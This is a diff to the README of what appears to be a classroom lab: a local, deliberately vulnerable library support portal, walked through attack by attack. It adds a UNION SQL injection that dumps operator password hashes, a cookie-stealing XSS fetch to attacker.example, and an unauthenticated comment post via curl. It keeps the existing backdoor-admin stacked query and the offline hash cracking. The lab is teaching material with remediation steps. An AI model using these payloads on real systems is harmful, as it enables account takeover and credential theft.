@@ -3,7 +3,7 @@
 > **Imaginary, didactic scenario.** The application in this repository plays the
 > role of the *support portal of the city library of a small town*. A support
 > team (the "operators") triages reported incidents. This walkthrough chains the
-> three vulnerabilities, exactly as presented in class. Everything below is run
+> vulnerabilities, exactly as presented in class. Everything below is run
 > **locally**, against your own instance.
 
 ## Cast
@@ -57,9 +57,27 @@ The condition is always true; we are logged in as the **first operator**
 > also sends a `csrf_token`, so fetch `GET /login` first and reuse the
 > `csrf_token` cookie/field.
 
-## 3. Add a backdoor administrator (stacked query, SQLite)
+## 3. Dump another table on screen (UNION injection)
 
-Still in the email field, submit:
+Now that we have an operator session, open `http://localhost:8080/tickets` and
+use the **search box** above the list. The search term is concatenated into the
+SQL query **and its result is displayed**, so a `UNION SELECT` can pull data
+from any table.
+
+The base query returns **9 columns**, so the payload must produce 9 columns too.
+Type:
+
+```
+%' UNION SELECT 1, 'x', password_hash, email, '', '', 'new', '2026-01-01 00:00:00', '2026-01-01 00:00:00' FROM operators --
+```
+
+Each operator now shows up as a ticket whose title is the **password hash** and
+whose description is the **email** — every credential in the database, on screen.
+Details: [`union-injection/README.md`](union-injection/README.md).
+
+## 4. Add a backdoor administrator (stacked query, SQLite)
+
+Back to the **login** email field, submit:
 
 ```
 '; INSERT INTO operators(email, first_name, last_name, password_hash, active, created_at)
@@ -77,7 +95,7 @@ sqlite3 data/ticketing.db "SELECT email FROM operators;"
 
 You can now log in normally as `evil@example.org` / `pwned`.
 
-## 4. Plant a stored XSS (stacked query, SQLite)
+## 5. Plant a stored XSS (stacked query, SQLite)
 
 Same trick, writing a ticket whose title carries a payload:
 
@@ -89,10 +107,30 @@ Same trick, writing a ticket whose title carries a payload:
 Open `http://localhost:8080/tickets/pwned`: the script runs in the browser.
 Details: [`stored-xss/README.md`](stored-xss/README.md).
 
-## 5. Crack a weak password offline
+## 6. Steal the operator session
 
-Steal the hash dump (`SELECT email, password_hash FROM operators;`) — or grab it
-through the SQL injection — then recover weak ones with the committed wordlist:
+Two independent ways, both available here:
+
+**a) Through the XSS (the cookie is not `HttpOnly`).** Plant a payload that
+exfiltrates the cookie:
+
+```html
+<script>fetch('http://attacker.example/steal?c='+document.cookie)</script>
+```
+
+Because the session cookie is **not** `HttpOnly`, `document.cookie` returns
+`session_token=<token>`: replay it as an operator.
+
+**b) Off the wire (plain HTTP).** The server speaks **HTTP**, not HTTPS, and the
+cookie carries no `Secure` flag. Capture the traffic (e.g. Wireshark on the
+loopback interface) while an operator browses, and read the
+`Cookie: session_token=...` header of any request — as well as the credentials
+in the `POST /login` body.
+
+## 7. Crack a weak password offline
+
+Use the hash dump from step 3 (or `SELECT email, password_hash FROM operators;`)
+and recover weak ones with the committed wordlist:
 
 ```bash
 cd docs/vulnerabilities/unsalted-hashing
@@ -114,14 +152,32 @@ Because the hash is **unsalted and fast**, this is instantaneous for any weak
 password — and tools like `hashcat` scale it massively. Details:
 [`unsalted-hashing/README.md`](unsalted-hashing/README.md).
 
-## 6. Remediation (what the exercise asks you to do)
+## 8. Comment without being logged in
+
+The comment endpoint checks neither the session nor the CSRF token. Log out,
+open any ticket URL (`/tickets/<token>`) and use the comment form — or post
+directly:
+
+```bash
+curl -s -X POST http://localhost:8080/tickets/<token>/comments \
+  -d 'author=Anonyme&comment=Commentaire%20inject%C3%A9'
+```
+
+No session cookie, no `csrf_token` field. The comment is stored and displayed on
+the public ticket page. Details:
+[`broken-access-control/README.md`](broken-access-control/README.md).
+
+## 9. Remediation (what the exercise asks you to do)
 
 - **SQL injection** → parameterized statements; never concatenate input.
 - **Password storage** → salted, slow KDF (PBKDF2/bcrypt/Argon2id).
 - **XSS** → let `html/template` escape; remove `safeHTML`.
+- **Session cookies** → set `HttpOnly` (and `Secure` over HTTPS).
+- **Access control** → require an operator session and validate the CSRF token
+  on every state-changing endpoint.
 - **Defense in depth** → least privilege for the DB user, restrict stacked
   statements, add CSP, monitor operator creation.
 
-> ⚠️ On PostgreSQL (non-default backend), the stacked queries of steps 3 and 4
+> ⚠️ On PostgreSQL (non-default backend), the stacked queries of steps 4 and 5
 > are rejected: `pgx` prepares the statement and PostgreSQL refuses multiple
-> commands. Only the `SELECT`-based attacks work there out of the box.
+> commands. The `SELECT`-based attacks (steps 2 and 3) work there out of the box.
